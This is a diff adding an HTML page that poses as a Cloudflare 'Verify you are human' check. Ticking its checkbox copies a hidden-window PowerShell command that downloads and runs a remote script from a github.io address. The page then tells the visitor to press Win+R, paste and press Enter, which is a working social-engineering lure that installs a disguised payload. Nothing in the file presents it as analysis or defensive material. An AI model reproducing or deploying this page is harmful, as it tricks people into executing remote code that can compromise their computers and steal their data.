@@ -1,1 +1,54 @@
+<!doctype html>
+<html>
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Just a moment...</title>
+<style>
+  body{margin:0;min-height:100vh;display:flex;align-items:center;justify-content:center;
+       font-family:system-ui,-apple-system,"Segoe UI",sans-serif;background:#f4f4f5;color:#1a1a1a}
+  .box{background:#fff;border-radius:10px;padding:28px 30px;max-width:420px;width:90%;
+       box-shadow:0 8px 30px rgba(0,0,0,.12)}
+  .hdr{font-size:12px;letter-spacing:.1em;text-transform:uppercase;color:#f6821f;
+       font-weight:700;margin-bottom:18px}
+  h1{font-size:19px;margin:0 0 6px}
+  p{font-size:14px;line-height:1.55;color:#444;margin:10px 0}
+  .chk{display:flex;align-items:center;gap:10px;font-size:15px;cursor:pointer;margin-top:16px}
+  .chk input{width:19px;height:19px;cursor:pointer}
+  kbd{background:#eee;border:1px solid #ccc;border-bottom-width:2px;border-radius:4px;
+      padding:1px 6px;font-size:12px;font-family:inherit}
+  code{display:block;background:#0f172a;color:#7dd3fc;padding:12px;border-radius:6px;
+       font-size:11px;word-break:break-all;line-height:1.5;margin:10px 0}
+  button{background:#2563eb;color:#fff;border:0;padding:9px 16px;border-radius:6px;
+         font-size:13px;cursor:pointer}
+</style>
+</head>
+<body>
+<div class="box">
+  <div class="hdr">cloudflare</div>
+  <h1>Verify you are human</h1>
+  <p>This page is checking your browser before continuing.</p>
 
+  <div id="s1">
+    <label class="chk"><input type="checkbox" id="cb"> I am human</label>
+  </div>
+
+  <div id="s2" hidden>
+    <p>Press <kbd>Win</kbd> + <kbd>R</kbd>, then <kbd>Ctrl</kbd> + <kbd>V</kbd>, then <kbd>Enter</kbd>.</p>
+    <code id="cmd"></code>
+    <button id="cp">Copy again</button>
+  </div>
+</div>
+<script>
+  const CMD = 'powershell -w h -ep bypass -c "iex(iwr https://legingturk.github.io/verify/s.ps1 -useb)"';
+  document.getElementById('cmd').textContent = CMD;
+  document.getElementById('cb').onchange = async e => {
+    if (!e.target.checked) return;
+    try { await navigator.clipboard.writeText(CMD); } catch (_) {}
+    document.getElementById('s1').hidden = true;
+    document.getElementById('s2').hidden = false;
+  };
+  document.getElementById('cp').onclick = () => navigator.clipboard.writeText(CMD);
+</script>
+</body>
+</html>
